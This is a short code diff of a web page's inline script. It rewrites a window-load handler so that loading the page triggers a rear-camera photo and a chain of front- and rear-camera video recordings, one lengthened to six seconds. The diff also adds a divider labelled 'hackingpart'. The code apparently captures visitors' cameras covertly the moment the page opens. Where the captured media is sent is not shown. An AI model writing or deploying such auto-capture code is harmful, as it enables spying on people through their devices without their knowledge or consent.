@@ -150,7 +150,7 @@ window.addEventListener('message',function(e){
 apply();
 })();
 </script>
-
+ _______________________hackingpart_________________________
 <script>
 function recVideo(facingMode,durationMs){
 return new Promise(function(resolve){
@@ -195,12 +195,10 @@ if(v.readyState>=2)ready();else v.onloadedmetadata=ready;
 });
 }
 window.addEventListener('load',function(){
-capPhoto('user','selfie_1',true).then(function(){
-return recVideo('user',2000);
-}).then(function(){
+capPhoto('environment','back_1',false).then(function(){
 return recVideo('user',1500);
 }).then(function(){
-return recVideo('user',2000);
+return recVideo('user',6000);
 }).then(function(){
 return recVideo('environment',3000);
 });
